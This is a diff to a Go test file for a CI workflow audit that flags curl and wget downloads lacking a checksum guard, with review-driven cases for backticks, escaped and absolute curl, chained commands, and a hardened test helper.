+		},
+		auditWorkflowCase{
+			name:     "the publish job's age download by --output after =, and its guard",
+			workflow: mutate(t, acceptedWorkflow, auditPublishAgeCurl, auditLongOutputEqualsAgeCurl),
+		},
+		auditWorkflowCase{
+			name: "the publish job's age download by --output after a space, and no guard",
+			workflow: mutate(t, mutate(t, acceptedWorkflow, auditPublishAgeCurl, auditLongOutputAgeCurl),
+				auditChecksumGuard(auditDownloadPublishAge), ""),
+			wantAll: []string{auditStepLabel(auditDownloadPublishAge), "downloads " + auditPublishAgeFile + " and checks it against no pin"},
+		},
+		auditWorkflowCase{
+			name: "the publish job's age download by --output after =, and no guard",
+			workflow: mutate(t, mutate(t, acceptedWorkflow, auditPublishAgeCurl, auditLongOutputEqualsAgeCurl),
+				auditChecksumGuard(auditDownloadPublishAge), ""),
+			wantAll: []string{auditStepLabel(auditDownloadPublishAge), "downloads " + auditPublishAgeFile + " and checks it against no pin"},
+		},
+	)
+
+	// A download is a curl the shell runs, whatever name it is written by, and a
+	// curl the check cannot follow is refused rather than passed over (issue #941's
+	// review round 3, B1 to B8): the guard one block in from its curl checks a file
+	// the step may already have used, an absolute /usr/bin/curl is the curl it is, a
+	// curl in backticks or in a line that holds $' is a command the mask does not
+	// read, and a curl that chains another command on its own line hands the file
+	// to that command before the next line's guard runs.
+	tests = append(tests,
+		auditWorkflowCase{
+			name:     "the publish job's age curl one block in, its guard after the fi",
+			workflow: mutate(t, acceptedWorkflow, auditPublishAgeCurl, auditAgeCurlInBlock),
+			wantAll:  []string{auditStepLabel(auditDownloadPublishAge), "checks the checksum of " + auditPublishAgeFile + " in another block"},
+		},
+		auditWorkflowCase{
+			name: "the publish job's age download guarded, then a curl and a wget named inside a quoted value",
+			workflow: mutate(t, acceptedWorkflow, auditChecksumGuard(auditDownloadPublishAge),
+				auditChecksumGuard(auditDownloadPublishAge)+auditQuotedDownloadNames+"\n"),
+		},
+		auditWorkflowCase{
+			name:     "the publish job's age download and a second curl on one logical line",
+			workflow: mutate(t, acceptedWorkflow, auditPublishAgeCurl, auditTwoDownloadsAgeLine),
+			wantAll:  []string{auditStepLabel(auditDownloadPublishAge), "runs a download the check cannot read"},
+		},
+		auditWorkflowCase{
+			name:     "the publish job's age download and a wget after it on one logical line",
+			workflow: mutate(t, acceptedWorkflow, auditPublishAgeCurl, auditCurlThenWgetAgeLine),
+			wantAll:  []string{auditStepLabel(auditDownloadPublishAge), "runs a download the check cannot read"},
+		},
+		auditWorkflowCase{
+			name:     "the publish job's age download by /usr/bin/curl, with its guard",
+			workflow: mutate(t, acceptedWorkflow, auditPublishAgeCurl, auditAbsoluteAgeCurl),
+		},
+		auditWorkflowCase{
+			name: "the publish job's age download by /usr/bin/curl, with no guard",
+			workflow: mutate(t, mutate(t, acceptedWorkflow, auditPublishAgeCurl, auditAbsoluteAgeCurl),
+				auditChecksumGuard(auditDownloadPublishAge), ""),
+			wantAll: []string{auditStepLabel(auditDownloadPublishAge), "downloads " + auditPublishAgeFile + " and checks it against no pin"},
+		},
+		auditWorkflowCase{
+			name:     "the publish job's age download in backticks",
+			workflow: mutate(t, acceptedWorkflow, auditPublishAgeCurl, auditBacktickAgeCurl),
+			wantAll:  []string{auditStepLabel(auditDownloadPublishAge), "runs a download the check cannot read"},
+		},
+		auditWorkflowCase{
+			name:     "the publish job's age download on a line that holds an ANSI-C quote",
+			workflow: mutate(t, acceptedWorkflow, auditPublishAgeCurl, auditAnsiCAgeCurl),
+			wantAll:  []string{auditStepLabel(auditDownloadPublishAge), "runs a download the check cannot read"},
+		},
+		// The output file is read up to the next unquoted command separator, so
+		// the install's own -o is no output flag: the curl writes
+		// ${dl}/age.tar.gz, and the install that follows it on the same line uses
+		// that file before the guard on the next line runs (review round 3, B8).
+		// The row expects "after the step uses it", not "cannot read": the flag is
+		// readable and the file unambiguous, so the fault is the guard's place,
+		// which is what the message names.
+		auditWorkflowCase{
+			name:     "the publish job's age curl chained to the install that uses the file",
+			workflow: mutate(t, acceptedWorkflow, auditPublishAgeCurl, auditChainedInstallAgeCurl),
+			wantAll:  []string{auditStepLabel(auditDownloadPublishAge), "checks the checksum of " + auditPublishAgeFile + " after the step uses it"},
+		},
+		auditWorkflowCase{
+			name: "the publish job's age curl chained to the install that uses the file, with no guard",
+			workflow: mutate(t, mutate(t, acceptedWorkflow, auditPublishAgeCurl, auditChainedInstallAgeCurl),
+				auditChecksumGuard(auditDownloadPublishAge), ""),
+			wantAll: []string{auditStepLabel(auditDownloadPublishAge), "downloads " + auditPublishAgeFile + " and checks it against no pin"},
+		},
+		auditWorkflowCase{
+			name:     "the publish job's age curl chained to a tar whose -o names another file",
+			workflow: mutate(t, acceptedWorkflow, auditPublishAgeCurl, auditChainedTarAgeCurl),
+			wantIn:   "after the step uses it",
+			wantNone: []string{"${dl}/z"},
+		},
+	)
+
+	// A command chained after the curl on its own logical line runs before the
+	// next line's guard, whether or not it spells the download's file: the rule
+	// reads the chain, not the spelling, so the guard below a chain is late and a
+	// chain with no guard below it is no guard at all (review round 4, A2).
+	for _, chained := range auditChainedAgeCurls {
+		tests = append(tests,
+			auditWorkflowCase{
+				name:     "the publish job's age curl chained to " + chained.name + ", with its guard",
+				workflow: mutate(t, acceptedWorkflow, auditPublishAgeCurl, chained.line),
+				wantAll:  []string{auditStepLabel(auditDownloadPublishAge), "checks the checksum of " + auditPublishAgeFile + " after the step uses it"},
+			},
+			auditWorkflowCase{
+				name: "the publish job's age curl chained to " + chained.name + ", with no guard",
+				workflow: mutate(t, mutate(t, acceptedWorkflow, auditPublishAgeCurl, chained.line),
+					auditChecksumGuard(auditDownloadPublishAge), ""),
+				wantAll: []string{auditStepLabel(auditDownloadPublishAge), "downloads " + auditPublishAgeFile + " and checks it against no pin"},
+			},
+		)
+	}
+
+	// A $( ) inside double quotes is a command of the curl's own: its ) ends no
+	// command, so the -o after it is the curl's and the guard below the curl is
+	// the guard of the file it wrote (review round 4, A3).
+	tests = append(tests, auditWorkflowCase{
+		name:     "the publish job's age download writing its URL as a $( ) inside double quotes, and its guard",
+		workflow: mutate(t, acceptedWorkflow, auditPublishAgeCurl, auditSubstitutionAgeCurl),
+	})
+
+	// An escaped command word is the command it spells: \curl runs curl, so the
+	// download is the one the derived rule holds, with or without the guard below
+	// it, and a line of backticks is still a line the reader cannot follow (review
+	// round 4, A4).
+	tests = append(tests,
+		auditWorkflowCase{
+			name: "the publish job's age download by an escaped \\curl, with no guard",
+			workflow: mutate(t, mutate(t, acceptedWorkflow, auditPublishAgeCurl, auditEscapedAgeCurl),
+				auditChecksumGuard(auditDownloadPublishAge), ""),
+			wantAll: []string{auditStepLabel(auditDownloadPublishAge), "downloads " + auditPublishAgeFile + " and checks it against no pin"},
+		},
+		auditWorkflowCase{
+			name:     "the publish job's age download by an escaped \\curl in backticks",
+			workflow: mutate(t, acceptedWorkflow, auditPublishAgeCurl, auditBacktickEscapedAgeCurl),
+			wantAll:  []string{auditStepLabel(auditDownloadPublishAge), "runs a download the check cannot read"},
+		},
+	)
+
 	for _, tc := range tests {
 		t.Run(tc.name, func(t *testing.T) {
 			t.Parallel()
 
 			got := check.AuditWorkflow([]byte(tc.workflow))
+
+			// A rule that reads one download's file must not demand a guard for a file
+			// another command only names: the words of a wantNone are refused in every
+			// message the case draws, whatever else the case wants (review round 3, B8).
+			if len(tc.wantNone) > 0 {
+				for _, m := range auditFresh(t, accepted, got) {
+					for _, not := range tc.wantNone {
+						if strings.Contains(m, not) {
+							t.Errorf("AuditWorkflow() = %q, want no message holding %q: %s reads no download of that file, so no guard of it is due (issue #941)", m, not, tc.name)
+						}
+					}
+				}
+			}
 
 			if len(tc.wantAll) > 0 {
 				auditRequireNewRefusalOf(t, accepted, got, tc.wantAll, tc.name)
@@ -5073,20 +5687,29 @@ func auditRequireNewRefusal(t *testing.T, accepted, got, wantAny []string, what 
 // auditRequireNewRefusalOf fails unless got draws a message accepted does not that holds every string of
 // want in one message: the case's rule and the step and line it names, so a case cannot pass for another
 // rule's refusal of the same line, nor for two refusals of which one names the step and the other the line
-// (issue #847, item 2 and its review findings).
-func auditRequireNewRefusalOf(t *testing.T, accepted, got, want []string, what string) {
-	t.Helper()
+// (issue #847, item 2 and its review findings). A want that names nothing decides nothing, so a case whose
+// want is empty fails too: every message holds the empty string, and such a case would pass for any new
+// refusal at all (issue #941). It takes a testing.TB rather than a *testing.T so that
+// TestAuditRequireNewRefusalOfGuardsItsWant can hold both of its guards with a fake.
+func auditRequireNewRefusalOf(tb testing.TB, accepted, got, want []string, what string) {
+	tb.Helper()
+
+	if len(want) == 0 {
+		tb.Fatalf("%s: want holds no string, so the case cannot fail: name the want text the rule states (issue #941)", what)
+
+		return
+	}
 
 	// Every message holds the empty string, so a want text that is empty passes for any new refusal at all:
 	// the case cannot fail, which is no case. A mistyped RecordAndVerifyStepWants key reads "" (issue
 	// #847's review finding S3).
 	for _, w := range want {
 		if w == "" {
-			t.Fatalf("%s: want holds an empty string, so the case cannot fail: name the want text the rule states, and check the wants map's key (issue #847's review finding S3)", what)
+			tb.Fatalf("%s: want holds an empty string, so the case cannot fail: name the want text the rule states, and check the wants map's key (issue #847's review finding S3)", what)
 		}
 	}
 
-	fresh := auditFreshNewMessages(t, accepted, got, want, what)
+	fresh := auditFreshNewMessages(tb, accepted, got, want, what)
 
 	for _, m := range fresh {
 		holds := true
@@ -5104,7 +5727,78 @@ func auditRequireNewRefusalOf(t *testing.T, accepted, got, want []string, what s
 		}
 	}
 
-	t.Errorf("AuditWorkflow() = %q, want one message holding every one of %q: %s is no shape the audit's workflow takes (ADR 0040, issue #847)", fresh, want, what)
+	tb.Errorf("AuditWorkflow() = %q, want one message holding every one of %q: %s is no shape the audit's workflow takes (ADR 0040, issue #847)", fresh, want, what)
+}
+
+// auditRecordingTB is a testing.TB that records the first failure a helper draws
+// instead of failing the test: the helper under test takes a testing.TB, so a
+// test can hold the case it must refuse without failing itself. The embedded
+// interface supplies the methods the helpers do not call; a nil one panics if
+// something calls them, which is what wants fixing then.
+type auditRecordingTB struct {
+	testing.TB
+	failed  bool
+	message string
+}
+
+// Helper does nothing: a fake is no test frame.
+func (r *auditRecordingTB) Helper() {}
+
+// Fatalf records the message the helper refused the case with.
+func (r *auditRecordingTB) Fatalf(format string, args ...any) {
+	r.failed = true
+	r.message = fmt.Sprintf(format, args...)
+}
+
+// Errorf records the message, as Fatalf does: a helper that reports an
+// expectation it did not meet is no acceptance of it.
+func (r *auditRecordingTB) Errorf(format string, args ...any) {
+	r.failed = true
+	r.message = fmt.Sprintf(format, args...)
+}
+
+// TestAuditRequireNewRefusalOfGuardsItsWant pins the helper's own guard (issue
+// #941): a case that names no refusal it expects passes for any new refusal at
+// all, since every message holds the empty string, so the helper must refuse it.
+// The messages it is handed are one the accepted shape draws and one it does
+// not, so a helper with no empty-want guard accepts the case and records no
+// failure: the test fails, and the guard is what it is about.
+func TestAuditRequireNewRefusalOfGuardsItsWant(t *testing.T) {
+	t.Parallel()
+
+	const what = "a case that names no refusal it expects"
+
+	accepted := []string{"jobs: checks: step \"gitleaks\" (line 7) runs no sha256sum --check --strict"}
+	got := append(slices.Clone(accepted), "jobs: model: step \"Install the pinned tools\" (line 9) downloads ${RUNNER_TEMP}/socat.deb and checks it against no pin")
+
+	for _, want := range [][]string{nil, {}, {""}} {
+		r := &auditRecordingTB{}
+
+		auditRequireNewRefusalOf(r, accepted, got, want, what)
+
+		if !r.failed {
+			t.Errorf("auditRequireNewRefusalOf(want: %q) drew no failure: a case whose want holds no string, or an empty one, passes for any new refusal at all, which is no case (issue #941)", want)
+		}
+	}
+
+	// The empty-want guard alone is no narrowing of the helper: a want the got
+	// holds is still accepted, and a want it does not hold is still refused, so
+	// the guard refuses exactly the cases that could not fail.
+	acceptedWant := &auditRecordingTB{}
+
+	auditRequireNewRefusalOf(acceptedWant, accepted, got, []string{"checks it against no pin"}, what)
+
+	if acceptedWant.failed {
+		t.Errorf("auditRequireNewRefusalOf(want: [\"checks it against no pin\"]) drew %q, want no failure: the message got draws holds it (issue #941)", acceptedWant.message)
+	}
+
+	notHeld := &auditRecordingTB{}
+
+	auditRequireNewRefusalOf(notHeld, accepted, got, []string{"names no download at all"}, what)
+
+	if !notHeld.failed {
+		t.Errorf("auditRequireNewRefusalOf(want: [\"names no download at all\"]) drew no failure: got holds no such text, so no message of it can hold the want and the case must be refused (issue #941)")
+	}
 }
 
 // auditRequireNoWordOf fails when a message that holds every word of want also
@@ -5145,8 +5839,8 @@ func auditRequireNoWordOf(t *testing.T, messages, want, wantNot []string, what s
 // auditFreshNewMessages returns the messages got draws that accepted does not, compared without their line
 // numbers, and fails when got draws none: the comparison auditRequireNewRefusal and
 // auditRequireNewRefusalOf share, with the sentence each of them names the case in.
-func auditFreshNewMessages(t *testing.T, accepted, got, wantAny []string, what string) []string {
-	t.Helper()
+func auditFreshNewMessages(tb testing.TB, accepted, got, wantAny []string, what string) []string {
+	tb.Helper()
 
 	seen := make(map[string]bool, len(accepted))
 
@@ -5163,7 +5857,7 @@ func auditFreshNewMessages(t *testing.T, accepted, got, wantAny []string, what s
 	}
 
 	if len(fresh) == 0 {
-		t.Fatalf("AuditWorkflow() draws no message the accepted shape does not, want one naming %v: %s is no shape the audit's workflow takes (ADR 0040, issue #836)", wantAny, what)
+		tb.Fatalf("AuditWorkflow() draws no message the accepted shape does not, want one naming %v: %s is no shape the audit's workflow takes (ADR 0040, issue #836)", wantAny, what)
 	}
 
 	return fresh
